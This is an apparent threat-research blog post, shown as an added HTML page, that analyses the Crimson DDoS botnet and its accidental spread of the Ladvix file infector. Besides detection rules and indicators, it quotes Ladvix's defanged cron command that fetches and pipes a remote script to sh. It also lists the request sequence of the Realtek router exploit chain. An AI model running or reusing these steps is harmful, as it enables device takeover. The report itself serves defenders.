@@ -1,0 +1,802 @@
+<!doctype html>
+
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Inside Crimson: A DDoS Botnet That Also Spreads the Ladvix File Infector · Chicken0248</title>
+<meta name="description" content="A server left open to the internet held a small botnet operation: source code, a command panel with user accounts, and bot files infected with the Ladvix file infector.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&amp;family=JetBrains+Mono:wght@500;700&amp;display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/assets/css/site.css">
+<script src="/assets/js/site.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div class="progress" aria-hidden="true"></div>
+<header class="dark hero-band">
+  <div class="glow glow-article" aria-hidden="true"></div>
+  <div class="wrap">
+    <header class="site-header">
+      <a class="brand" href="/">Chicken0248<span>.</span></a>
+      <div class="header-right">
+        <nav class="navlinks" aria-label="Main"><a href="/reports/index.html" aria-current="page">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        <a class="btn btn-ink" href="mailto:mr.warawut@chicken0248.fyi">Contact</a>
+        <details class="menu">
+          <summary class="icon-btn" aria-label="Menu"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 6h18v2H3zm0 5h18v2H3zm0 5h18v2H3z"/></svg></summary>
+          <nav class="menu-panel" aria-label="Main (mobile)"><a href="/reports/index.html">Reports</a><a href="/research/index.html">Research</a><a href="/reviews/index.html">Reviews</a><a href="/#labs">Labs</a><a href="/#certifications">Certifications</a></nav>
+        </details>
+      </div>
+    </header>
+    <div class="art-hero">
+      <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a> / <a href="/reports/index.html">Reports</a> / <span aria-current="page">Crimson botnet</span></nav>
+      <div class="kind"><span class="pill pill-ink">THREAT RESEARCH</span><span class="pill pill-dark">Crimson</span><span class="pill pill-tlp">TLP:CLEAR</span></div>
+      <h1>Inside Crimson: A DDoS Botnet That Also Spreads the Ladvix File Infector</h1>
+      <p class="dek">A server left open to the internet held a small botnet operation: source code, a command panel with user accounts, and bot files infected with the Ladvix file infector.</p>
+      <div class="art-meta"><span><b>January 1, 2027</b></span><span>16 min read</span><span>Warawut Manosong (Chicken0248)</span></div>
+      
+      <dl class="facts facts-dark">
+        <div><dt>Platform</dt><dd>Crimson</dd></div>
+        <div><dt>Date of report</dt><dd>January 1, 2027</dd></div>
+        <div><dt>Prepared by</dt><dd>Warawut Manosong (Chicken0248)</dd></div>
+        <div><dt>Classification</dt><dd>TLP:CLEAR</dd></div>
+      </dl>
+    </div>
+  </div>
+</header>
+<main id="main">
+
+<div class="cover-band"><div class="wrap"><figure class="cover"><img src="/assets/reports/crimson-botnet-uncover/cover.png" alt="Crimson botnet threat report cover" width="1200" height="630"></figure></div></div>
+<div class="wrap">
+  <div class="art-body">
+    <article class="prose">
+<details class="toc-mobile"><summary>On this page</summary><ol><li><a href="#introduction">Introduction</a></li><li><a href="#inside-the-platform">Inside the Platform</a></li><li><a href="#infrastructure-and-activity">Infrastructure and Activity</a></li><li><a href="#defending-against-it">Defending Against It</a></li><li><a href="#attribution-and-conclusion">Attribution and Conclusion</a></li><li><a href="#indicators">Indicators</a></li><li><a href="#mitre-att-ck">MITRE ATT&CK</a></li><li><a href="#limitations">Limitations</a></li></ol></details><aside class="takeaways" aria-labelledby="kt"><p class="lbl" id="kt">Key takeaways</p><ul><li>The operator's source, command panel and target lists were all on one open server.</li><li>The 64-bit Linux and Android bot files offered for download carry the Ladvix file infector, probably by accident (an inference).</li><li>The bot is a Go program with its own source, not Mirai as public tags say.</li><li>The same bot code is on three other servers. Shared ownership is not proven.</li><li>One router login is recorded. No attack was observed.</li></ul></aside><section id="introduction" aria-labelledby="introduction-h"><h2 id="introduction-h"><span class="num">01</span>Introduction</h2><p>A server left open to the internet held most of a small botnet operation: the bot's source code, the command server with its user accounts, tools for breaking into routers and other devices, and lists of addresses to try them on. The command panel calls itself Crimson.</p>
+<p>The bot takes over routers built on Realtek's software kit, then waits for orders to flood a target with traffic (a DDoS attack). We also found that several of the operator's Linux and Android bot files are infected with other malware. The malware is Ladvix, a file infector. Running one of these files starts Ladvix first and then the bot. Ladvix does not appear anywhere in the operator's source. The likeliest explanation is that the operator's own machine caught it and has been passing it on. That is an inference, and the evidence for it is set out below.</p>
+<p>The same bot code also turned up on three other open servers, each pointing its copy at a different address. Whether those belong to the same people is not known.</p>
+<p>Nothing here identifies a person or a known group, and no attack was observed running. Confidence that the server holds one working kit is high. Confidence about who runs it is low.</p></section><section id="inside-the-platform" aria-labelledby="inside-the-platform-h"><h2 id="inside-the-platform-h"><span class="num">02</span>Inside the Platform</h2><p>Crimson has three parts:</p>
+<ul>
+<li><strong>The bot</strong> runs on each infected device. It attacks the target it is given, and it also looks for more routers to break into. It is written in Go.</li>
+<li><strong>The command server</strong> runs on the operator's machine. Users log in to it to start attacks, and it passes those orders to the bots. It is also written in Go.</li>
+<li><strong>Two extra spreading tools</strong> go after other kinds of devices: one for Android (written in C) and one for Baicells LTE equipment (a Python script).</li>
+</ul>
+<figure><a href="/assets/reports/crimson-botnet-uncover/component-diagram.svg"><img src="/assets/reports/crimson-botnet-uncover/component-diagram.svg" loading="lazy" alt="How the parts fit. Dashed lines are things the code can do that were not observed."></a><figcaption><b>Figure 1</b>How the parts fit. Dashed lines are things the code can do that were not observed.</figcaption></figure>
+<h3>The command server</h3>
+<p>The server does four jobs on four ports.</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Port</th>
+<th>What it does</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>2222</td>
+<td>SSH control panel where users type attack commands</td>
+</tr>
+<tr>
+<td>9111</td>
+<td>Accepts connections from bots</td>
+</tr>
+<tr>
+<td>1001</td>
+<td>Hands out bot builds for download</td>
+</tr>
+<tr>
+<td>3333</td>
+<td>Web API that launches attacks</td>
+</tr>
+</tbody>
+</table></div>
+<p>There are two ways to start an attack:</p>
+<ul>
+<li><strong>Control panel.</strong> The user logs in over SSH and types commands into a text menu. The menu can also list the attack types, show running attacks and count the connected bots.</li>
+<li><strong>Web link.</strong> The user opens a single web address that contains their username, password and the details of the attack: what to hit, for how long and with which attack type. A script or another website can do this automatically.</li>
+</ul>
+<p>The web link has a weakness. Because the password is part of the address, it can end up saved in web server or proxy logs.</p>
+<p>When a bot connects, it reports its processor type, core count and memory. The server uses the processor type to group bots, and an administrator can list them.</p>
+<h3>Accounts</h3>
+<p>Each account carries an expiry date, a maximum attack length, a limit on simultaneous attacks, a cooldown between attacks, and flags for VIP, reseller, administrator and API access.</p>
+<pre class="has-copy"><span class="code-label">json</span><code>{
+  &quot;user2&quot;: {
+    &quot;password&quot;: &quot;[redacted]&quot;,
+    &quot;max_time&quot;: 60,
+    &quot;concurrents&quot;: 1,
+    &quot;max_bots&quot;: 0,
+    &quot;cooldown&quot;: 30,
+    &quot;vip&quot;: false,
+    &quot;reseller&quot;: false,
+    &quot;admin&quot;: false,
+    &quot;api&quot;: false,
+    &quot;expiry&quot;: 1772457263
+  },
+  &quot;root&quot;: {
+    &quot;password&quot;: &quot;[redacted]&quot;,
+    &quot;max_time&quot;: 9999999999,
+    &quot;concurrents&quot;: 1,
+    &quot;max_bots&quot;: 0,
+    &quot;cooldown&quot;: 10,
+    &quot;vip&quot;: true,
+    &quot;reseller&quot;: false,
+    &quot;admin&quot;: true,
+    &quot;api&quot;: true,
+    &quot;expiry&quot;: 0
+  }
+}
+</code></pre>
+<p><em>The two accounts on this server, with passwords removed.</em></p>
+<p>This looks like a paid attack service. No payment records or price list were found, so the business model is unproven. Only two accounts exist: an administrator with no expiry, and a second one capped at 60-second attacks and one attack at a time, expired since March 2026. It reads like a trial or a test account.</p>
+<p>A Telegram bot offers another way in, limited to 30-second UDP floods. Its access token is written into the server code, so anyone who obtains the program can take over that bot.</p>
+<h3>Attack types</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Group</th>
+<th>Commands</th>
+<th>What it does</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Plain floods</td>
+<td><code>udp</code>, <code>tcp</code>, <code>std</code>, <code>hex</code></td>
+<td>Fill the link with packets or connections</td>
+</tr>
+<tr>
+<td>High packet rate</td>
+<td><code>pps</code>, <code>ppsraw</code>, <code>udpspoof</code></td>
+<td>Small packets sent very fast, one variant with a forged sender</td>
+</tr>
+<tr>
+<td>Games</td>
+<td><code>game</code>, <code>fort</code></td>
+<td>UDP floods tuned for game servers</td>
+</tr>
+<tr>
+<td>Protection bypass</td>
+<td><code>ovh</code>, <code>voult</code>, <code>handshake</code></td>
+<td>Aimed at hosting-provider filtering and connection handling</td>
+</tr>
+<tr>
+<td>Amplification</td>
+<td><code>ntp</code></td>
+<td>Uses public time servers to multiply traffic</td>
+</tr>
+<tr>
+<td>Lightweight</td>
+<td><code>ping</code></td>
+<td>Repeated TCP pings</td>
+</tr>
+<tr>
+<td>Web</td>
+<td><code>tls</code>, <code>tlsplus</code>, <code>tlsplusbypass</code>, <code>priv7</code>, <code>browser</code>, <code>cloudflare</code></td>
+<td>Web requests, some through proxies or imitating a browser</td>
+</tr>
+</tbody>
+</table></div>
+<p>The names and descriptions are the operator's own help text. Whether the bypass methods get past any real filter was not tested.</p>
+<h3>Getting onto routers</h3>
+<p>The bot spreads itself. It starts 100 parallel workers that each pick a random public address and look for a router to take over.</p>
+<figure><a href="/assets/reports/crimson-botnet-uncover/attack-chain.svg"><img src="/assets/reports/crimson-botnet-uncover/attack-chain.svg" loading="lazy" alt="The router break-in. Steps 4 to 6 are read from the code; no successful run of them was observed."></a><figcaption><b>Figure 2</b>The router break-in. Steps 4 to 6 are read from the code; no successful run of them was observed.</figcaption></figure>
+<pre class="has-copy"><span class="code-label">requests</span><code>1  GET  /                   expects &quot;Server: Boa&quot;
+2  GET  /config.dat         expects a file download
+3  GET  /config.dat         decompressed, login read out
+4  GET  /login.htm          looks for &quot;getSanvas&quot;
+5  POST /boafrm/formLogin   {&quot;topicurl&quot;:&quot;setting/getSanvas&quot;}
+6  POST /boafrm/formLogin   username, password, CAPTCHA
+7  POST /boafrm/formSysCmd  command field carries the loader
+
+User-Agent on the hand-built requests: Hello World
+</code></pre>
+<p><em>The requests a targeted router would receive, in order.</em></p>
+<p>The worm first checks that the web server calls itself Boa, the small web server shipped with Realtek's kit. It then asks for the router's configuration file. On a vulnerable device that file downloads without a login. It is compressed, so the bot carries its own decompression routine, and once unpacked it gives up the administrator name and password.</p>
+<p>Some models ask for a CAPTCHA at login. The CAPTCHA text can be fetched by name from the router itself, so the bot simply asks for it and types it back. After logging in, it looks for the system command page and submits a command that downloads and runs the loader script. Two request formats are tried, because firmware versions differ.</p>
+<p>The chain matches four published flaws: CVE-2019-19822 (configuration download), CVE-2019-19823 (plaintext passwords), CVE-2019-19824 (command injection) and CVE-2019-19825 (CAPTCHA bypass). The match comes from reading the code, not from testing a device. These flaws date from 2019, so the routers at risk are the ones that never received a fix.</p>
+<p>The loader script moves to a writable folder, downloads each processor build in turn with two different download tools, runs it and deletes the file. It does not check which processor the router has. It tries them all and lets the wrong ones fail.</p>
+<h3>On an infected device</h3>
+<p>Before doing anything else the bot copies itself under the name <code>sysd</code> into the first writable folder of <code>/usr/bin</code>, <code>/data/local/tmp</code>, <code>/tmp</code> and <code>/var/run</code>. It adds a launch line to the start-up scripts and shell profiles that exist, then connects out on port 9111. Because the copy happens first, the loader deleting its download changes nothing.</p>
+<p>The launch line does not survive everywhere. Many routers keep these files in memory and lose them on restart, in which case the worm has to find the device again.</p>
+<h3>Android devices</h3>
+<p>Some Android devices have a developer feature, Android Debug Bridge, left open to the internet on port 5555. Anyone who connects to it can run commands on the device without a password.</p>
+<p>The Android spreading tool uses this opening:</p>
+<ol>
+<li>A port scanner finds addresses with port 5555 open and passes them to the tool.</li>
+<li>The tool connects to each device and sends one long command.</li>
+<li>The command downloads a script. It tries several ways of downloading, because not every device has the same download programs.</li>
+<li>The script downloads the bot, runs it, then deletes itself.</li>
+</ol>
+<p>The script fetches versions of the bot for x86, ARM and MIPS processors, and also a second bot that can only flood. These downloads come from a different server than the one used for routers.</p>
+<h3>Baicells LTE equipment</h3>
+<p>Baicells makes equipment for 4G (LTE) mobile networks, such as base stations and routers. A short Python script tries to break into these devices:</p>
+<ol>
+<li>It looks for the device's web management page.</li>
+<li>It sends a command to one of the scripts behind that page.</li>
+<li>The command tells the device to download the ARM version of the bot and run it.</li>
+</ol>
+<p>This script was probably not written by the same person as the rest of the code. It looks different, its first lines call it a private zero-day (an attack on a flaw with no fix yet), and a note saved beside it mentions a price of 500 euro. It was likely bought or passed on.</p>
+<p>The script also has a mistake. To decide whether the attack worked, it checks the first page it loaded instead of the device's reply to the command. As a result it would never report a success.</p>
+<h3>The infection: Ladvix</h3>
+<p>Ladvix is Linux malware that spreads by copying itself into other programs, the way a classic computer virus does. In the infected files here, the first 8,407 bytes are Ladvix and the rest is the bot.</p>
+<p>When someone runs an infected file, this happens:</p>
+<ol>
+<li>Ladvix creates a task that runs every hour. The task downloads a script from <code>cf0[.]pw</code> and runs it. Ladvix then locks the task file so it cannot easily be edited or deleted.</li>
+<li>It copies itself into other 64-bit programs in the same folder, and into <code>/bin/ls</code>, the command that lists files.</li>
+<li>It leaves the text <code>bongripz4jezuz</code> in each file it infects, so that it does not infect the same file twice.</li>
+<li>It starts the original program, here the bot, so nothing looks wrong.</li>
+</ol>
+<p>SonicWall has published <a href="https://www.sonicwall.com/blog/ladvix-elf-infector-malware-analysis">an analysis of Ladvix</a> that describes the same text marker and code of about the same size.</p>
+<p>The scheduled job contains one command:</p>
+<pre class="has-copy"><span class="code-label">sh</span><code>#!/bin/sh
+
+ wget --quiet hxxp://cf0[.]pw/0/etc/cron.hourly/0 -O- 2&gt;/dev/null|sh&gt;/dev/null 2&gt;&amp;1
+</code></pre>
+<p>Whoever controls that address decides what the script does, and can change it at any time. Infected machines will run the new version within the hour. We requested the script once, on 26 December 2026. The server accepted the connection and closed it without sending anything, so we do not know what it gives an infected machine. That does not mean it is inactive.</p>
+<h3>Probably an accident</h3>
+<p>The server also held a backup of the bot from March, and those files are clean. The 64-bit Linux and Android files offered for download in September and October are infected. Ladvix only infects 64-bit Linux programs, which explains why the other versions were left alone.</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Version</th>
+<th>Infected in March?</th>
+<th>Reported to (March)</th>
+<th>Infected when served?</th>
+<th>Reported to (served)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>amd64</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td><strong>yes</strong></td>
+<td><code>185.226.92[.]150</code></td>
+</tr>
+<tr>
+<td><code>android_arm64</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td><strong>yes</strong></td>
+<td><code>185.226.92[.]150</code></td>
+</tr>
+<tr>
+<td><code>arm64</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td><strong>yes</strong></td>
+<td><code>185.226.93[.]242</code></td>
+</tr>
+<tr>
+<td><code>arm</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td>no</td>
+<td><code>185.226.92[.]150</code></td>
+</tr>
+<tr>
+<td><code>mips</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td>no</td>
+<td><code>185.226.92[.]150</code></td>
+</tr>
+<tr>
+<td><code>mipsle</code></td>
+<td>no</td>
+<td><code>91.12.247[.]236</code></td>
+<td>no</td>
+<td><code>185.226.92[.]150</code></td>
+</tr>
+</tbody>
+</table></div>
+<p><em>"Reported to" is the command server address built into each file. Only the 64-bit versions served later are infected.</em></p>
+<p>Nothing from Ladvix appears in the operator's source code. We think the machine that builds or hosts the bot caught it some time after March, and the operator has not noticed. They could have added it on purpose, and we cannot rule that out.</p>
+<p>Either way, if you ran one of these files as administrator, assume your machine has both the bot and Ladvix.</p></section><section id="infrastructure-and-activity" aria-labelledby="infrastructure-and-activity-h"><h2 id="infrastructure-and-activity-h"><span class="num">03</span>Infrastructure and Activity</h2><p>The bot's server address is filled in when it is built, so different builds call home to different places. Most point at two neighbouring addresses in one Turkish network. Builds in the March backup point at a German internet provider address, probably a temporary one.</p>
+<h3>The same code on other servers</h3>
+<p>Searching every collected server for the worm's request strings found the same Go project on three more.</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Server</th>
+<th>Collected</th>
+<th>What was there</th>
+<th>Where its bot calls home</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>176.65.139[.]219</code></td>
+<td>3 October 2026</td>
+<td>One Windows build</td>
+<td><code>45.135.193[.]195</code></td>
+</tr>
+<tr>
+<td><code>185.213.240[.]64</code></td>
+<td>3 October 2026</td>
+<td>One MIPS build</td>
+<td>itself</td>
+</tr>
+<tr>
+<td><code>5.83.134[.]37</code></td>
+<td>18 November 2026</td>
+<td>A full set of builds and a loader</td>
+<td>itself</td>
+</tr>
+</tbody>
+</table></div>
+<p>All three share the project name, the router chain and the <code>sysd</code> persistence name. They were built with different Go versions and carry fewer flood functions than the builds here, so they are different versions of the code. None of the three carries Ladvix.</p>
+<p>This does not show one operator. The same person may run several servers, or the code may be sold, shared or leaked. It does show that blocking one server's addresses will not cover the family.</p>
+<h3>Logs and lists</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>What was found</th>
+<th>Size</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Main target list</td>
+<td>about 1.94 million addresses</td>
+</tr>
+<tr>
+<td>Shorter target list</td>
+<td>598 addresses</td>
+</tr>
+<tr>
+<td>Devices stored with passwords</td>
+<td>3</td>
+</tr>
+<tr>
+<td>Successful logins recorded by the operator's tool</td>
+<td>1</td>
+</tr>
+</tbody>
+</table></div>
+<p>The lists together hold 1,938,065 different public addresses in 225 countries.</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Country</th>
+<th>Addresses</th>
+<th>Share</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>United States</td>
+<td>838,842</td>
+<td>43.3%</td>
+</tr>
+<tr>
+<td>China</td>
+<td>209,177</td>
+<td>10.8%</td>
+</tr>
+<tr>
+<td>Germany</td>
+<td>164,114</td>
+<td>8.5%</td>
+</tr>
+<tr>
+<td>Singapore</td>
+<td>68,780</td>
+<td>3.5%</td>
+</tr>
+<tr>
+<td>Russia</td>
+<td>65,749</td>
+<td>3.4%</td>
+</tr>
+<tr>
+<td>France</td>
+<td>61,956</td>
+<td>3.2%</td>
+</tr>
+<tr>
+<td>United Kingdom</td>
+<td>38,692</td>
+<td>2.0%</td>
+</tr>
+<tr>
+<td>Canada</td>
+<td>28,590</td>
+<td>1.5%</td>
+</tr>
+<tr>
+<td>Lithuania</td>
+<td>25,663</td>
+<td>1.3%</td>
+</tr>
+<tr>
+<td>United Arab Emirates</td>
+<td>23,683</td>
+<td>1.2%</td>
+</tr>
+<tr>
+<td>Brazil</td>
+<td>23,640</td>
+<td>1.2%</td>
+</tr>
+<tr>
+<td>Japan</td>
+<td>22,507</td>
+<td>1.2%</td>
+</tr>
+<tr>
+<td>Netherlands</td>
+<td>19,087</td>
+<td>1.0%</td>
+</tr>
+<tr>
+<td>Seychelles</td>
+<td>18,843</td>
+<td>1.0%</td>
+</tr>
+<tr>
+<td>Hong Kong</td>
+<td>17,903</td>
+<td>0.9%</td>
+</tr>
+<tr>
+<td>210 other countries and unmatched</td>
+<td>310,839</td>
+<td>16.0%</td>
+</tr>
+<tr>
+<td><strong>Total</strong></td>
+<td><strong>1,938,065</strong></td>
+<td><strong>100%</strong></td>
+</tr>
+</tbody>
+</table></div>
+<p>The spread looks like indiscriminate scanning, not a campaign against one country. The country is the one each address block is registered to, which can differ from where a device sits. An address on a list does not show the device was broken into, and no list shows how many bots the operator controls.</p></section><section id="defending-against-it" aria-labelledby="defending-against-it-h"><h2 id="defending-against-it-h"><span class="num">04</span>Defending Against It</h2><div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Where</th>
+<th>Look for</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Linux servers</td>
+<td><code>/etc/cron.hourly/0</code> that cannot be deleted (clear the flag with <code>chattr -i</code> first)</td>
+</tr>
+<tr>
+<td>Linux programs</td>
+<td>The marker <code>bongripz4jezuz</code> or its encoded form <code>Ym9uZ3JpcHo0amV6dXoK</code>, starting with <code>/bin/ls</code></td>
+</tr>
+<tr>
+<td>Linux devices</td>
+<td>A program named <code>sysd</code> in <code>/usr/bin</code>, <code>/tmp</code>, <code>/var/run</code> or <code>/data/local/tmp</code>, and start-up lines that run it</td>
+</tr>
+<tr>
+<td>Router web logs</td>
+<td>A download of <code>/config.dat</code>, then requests to <code>/boafrm/formLogin</code> and <code>/boafrm/formSysCmd</code></td>
+</tr>
+<tr>
+<td>Android devices</td>
+<td>Debugging exposed on port 5555</td>
+</tr>
+<tr>
+<td>Network</td>
+<td>Outbound connections to port 9111, and any request for <code>cf0[.]pw</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>Two rules cover the most durable traces. The first YARA rule finds Ladvix by its marker. The second finds this bot by three strings from its router chain.</p>
+<pre class="has-copy"><span class="code-label">yara</span><code>rule Ladvix_ELF_infector_stub
+{
+    meta:
+        description = &quot;ELF file carrying the Ladvix infector marker near the start of the file&quot;
+        author = &quot;Chicken0248&quot;
+    strings:
+        $marker = &quot;Ym9uZ3JpcHo0amV6dXoK&quot; ascii
+    condition:
+        uint32(0) == 0x464c457f and $marker in (0..16384)
+}
+
+rule Crimson_router_worm
+{
+    meta:
+        description = &quot;Go bot with the Realtek Boa router exploit chain&quot;
+        author = &quot;Chicken0248&quot;
+    strings:
+        $a = &quot;/boafrm/formSysCmd&quot; ascii
+        $b = &quot;setting/getSanvas&quot; ascii
+        $c = &quot;User-Agent: Hello World&quot; ascii
+    condition:
+        all of them
+}
+</code></pre>
+<p>Run across every sample collected by this project, about 108,000 unique files, the infector rule matched only files from two of the servers described here. The worm rule matched files from the five servers in this report and no others. That is a check against one private collection, not a measured false-positive rate.</p>
+<p>This Sigma rule watches for the files both programs create. Its syntax was validated, but it has not been run against real logs.</p>
+<pre class="has-copy"><span class="code-label">yaml</span><code>title: Ladvix Cron Job or Crimson Bot Dropped as sysd
+id: 6f0c3b9e-2d4a-4c57-9a1e-0f7d3b8a5c21
+status: experimental
+description: Detects the file-creation paths used by the Ladvix infector and by the Crimson bot persistence routine
+author: Chicken0248
+date: 2026-12-26
+tags:
+    - attack.persistence
+    - attack.t1053.003
+    - attack.t1037.004
+logsource:
+    product: linux
+    category: file_event
+detection:
+    selection:
+        TargetFilename:
+            - '/etc/cron.hourly/0'
+            - '/usr/bin/sysd'
+            - '/var/run/sysd'
+            - '/tmp/sysd'
+            - '/data/local/tmp/sysd'
+    condition: selection
+falsepositives:
+    - A locally built program that happens to be named sysd
+level: medium
+</code></pre>
+<p>Replace or isolate routers that no longer get firmware updates, and close web management to the internet. Block the addresses in Appendix A, checking the temporary ones first.</p></section><section id="attribution-and-conclusion" aria-labelledby="attribution-and-conclusion-h"><h2 id="attribution-and-conclusion-h"><span class="num">05</span>Attribution and Conclusion</h2><p>The source, panel name and server addresses on this server point to one operator or a very small team. "Crimson" is the name they gave their own panel. The copies on other servers leave open whether they wrote the code or obtained it. No personal identity, location or link to a known group was established.</p>
+<p>The bot itself is not new to public scanners: the builds were already listed on MalwareBazaar, mostly under the Mirai tag. That tag does not fit. The code is a Go program of its own, and the operator holds its source. What the open server adds is the view from the other side: how the pieces fit, how access is shared out, and that the operator seems to be shipping a virus without noticing.</p></section><section id="indicators" aria-labelledby="indicators-h"><h2 id="indicators-h"><span class="num">06</span>Indicators</h2><h3>Network</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Port</th>
+<th>Role</th>
+<th>Evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>185.226.92[.]150</code></td>
+<td>80, 1001, 9111</td>
+<td>Loader, downloads, command server</td>
+<td>Builds and source</td>
+</tr>
+<tr>
+<td><code>185.226.93[.]242</code></td>
+<td>1001, 9111</td>
+<td>Command server and downloads</td>
+<td>Builds</td>
+</tr>
+<tr>
+<td><code>185.226.93[.]120</code></td>
+<td>1001</td>
+<td>Downloads</td>
+<td>Payload notes</td>
+</tr>
+<tr>
+<td><code>185.226.92[.]31</code></td>
+<td>1001</td>
+<td>Downloads</td>
+<td>Same kit served</td>
+</tr>
+<tr>
+<td><code>185.226.92[.]155</code></td>
+<td>1001</td>
+<td>Downloads</td>
+<td>Loader script</td>
+</tr>
+<tr>
+<td><code>185.136.205[.]173</code></td>
+<td>1001</td>
+<td>Downloads and a command server</td>
+<td>Loader script, one build</td>
+</tr>
+<tr>
+<td><code>94.143.231[.]23</code></td>
+<td>80, 9111</td>
+<td>Android and router payloads, second bot</td>
+<td>Source and build</td>
+</tr>
+<tr>
+<td><code>172.245.186[.]149</code></td>
+<td>not stated</td>
+<td>Payload for the Baicells script</td>
+<td>Script that may be third-party</td>
+</tr>
+<tr>
+<td><code>91.12.247[.]236</code>, <code>91.12.252[.]180</code>, <code>91.12.255[.]185</code></td>
+<td>9111, 5001</td>
+<td>Older or test servers, likely temporary</td>
+<td>Builds and a tool default</td>
+</tr>
+<tr>
+<td><code>cf0[.]pw</code></td>
+<td>80</td>
+<td>Ladvix download</td>
+<td>Infector code</td>
+</tr>
+<tr>
+<td><code>176.65.139[.]219</code></td>
+<td>80</td>
+<td>Serves the same bot code; ownership unknown</td>
+<td>Collected build</td>
+</tr>
+<tr>
+<td><code>45.135.193[.]195</code></td>
+<td>not stated</td>
+<td>Server address for that build</td>
+<td>Collected build</td>
+</tr>
+<tr>
+<td><code>185.213.240[.]64</code></td>
+<td>80</td>
+<td>Serves the same bot code; ownership unknown</td>
+<td>Collected build</td>
+</tr>
+<tr>
+<td><code>5.83.134[.]37</code></td>
+<td>5001</td>
+<td>Serves the same bot code; ownership unknown</td>
+<td>Collected builds</td>
+</tr>
+</tbody>
+</table></div>
+<p>SSH host key of the command panel: <code>SHA256:PEJedEUGNejuNlvjw3N72c4RZxfOcccbngA0Gqvl39E</code></p>
+<h3>Files</h3>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th>SHA-256</th>
+<th>What it is</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><span class="hash">4659ff6c9cfc4098fc9f6650152f9e351883bda1a8fa21fd16101c8b46852751</span></td>
+<td>Ladvix stub, cut from a build</td>
+</tr>
+<tr>
+<td><span class="hash">7c1bd97197781beb3d410a0eaf7103bafe2961da44f7b0a331c2d0d6e94c5e14</span></td>
+<td>64-bit x86 bot with Ladvix</td>
+</tr>
+<tr>
+<td><span class="hash">de85991fa5ddbed3360c31ea412c9a8b41d42531a81863ef2a7cfac34de3e37c</span></td>
+<td>64-bit Android bot with Ladvix</td>
+</tr>
+<tr>
+<td><span class="hash">ada33a0316d364d1d3be6d23ca2e590c16db7d845795619935e42e53f9293f6b</span></td>
+<td>64-bit ARM bot with Ladvix</td>
+</tr>
+<tr>
+<td><span class="hash">add3a24af01e12693ff8afe21713f9b784e9fb741d6c03587783f6fa3348ec02</span></td>
+<td>Bot for MIPS routers</td>
+</tr>
+<tr>
+<td><span class="hash">6be52f150e87c8918370420c36df9c535c9c31f4c97b93af2e982694b6785860</span></td>
+<td>Windows build of the bot</td>
+</tr>
+<tr>
+<td><span class="hash">5776096a8b31474f2a344b39afe81320e26208804702eb639cfc5cc786cc072d</span></td>
+<td>Second, flood-only bot</td>
+</tr>
+</tbody>
+</table></div></section><section id="mitre-att-ck" aria-labelledby="mitre-att-ck-h"><h2 id="mitre-att-ck-h"><span class="num">07</span>MITRE ATT&amp;CK</h2><div class="table-wrap"><table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>ID</th>
+<th>Evidence found on the server</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Scanning IP Blocks</td>
+<td>T1595.001</td>
+<td>Random address generator and target lists</td>
+</tr>
+<tr>
+<td>Exploit Public-Facing Application</td>
+<td>T1190</td>
+<td>Router and LTE exploit code</td>
+</tr>
+<tr>
+<td>Credentials in Files</td>
+<td>T1552.001</td>
+<td>Passwords decoded from router configuration files</td>
+</tr>
+<tr>
+<td>Ingress Tool Transfer</td>
+<td>T1105</td>
+<td>Loader scripts</td>
+</tr>
+<tr>
+<td>Cron</td>
+<td>T1053.003</td>
+<td>Infector's hourly job</td>
+</tr>
+<tr>
+<td>RC Scripts</td>
+<td>T1037.004</td>
+<td>Bot start-up lines</td>
+</tr>
+<tr>
+<td>Unix Shell Configuration Modification</td>
+<td>T1546.004</td>
+<td>Bot adds itself to shell profiles</td>
+</tr>
+<tr>
+<td>Linux File and Directory Permissions Modification</td>
+<td>T1222.002</td>
+<td>Job file locked against changes</td>
+</tr>
+<tr>
+<td>Compromise Host Software Binary</td>
+<td>T1554</td>
+<td>Infector writes itself into programs</td>
+</tr>
+<tr>
+<td>Non-Standard Port</td>
+<td>T1571</td>
+<td>Bot traffic on 9111</td>
+</tr>
+<tr>
+<td>Network Denial of Service</td>
+<td>T1498</td>
+<td>Flood methods</td>
+</tr>
+</tbody>
+</table></div></section><section id="limitations" aria-labelledby="limitations-h"><h2 id="limitations-h"><span class="num">08</span>Limitations</h2><ul>
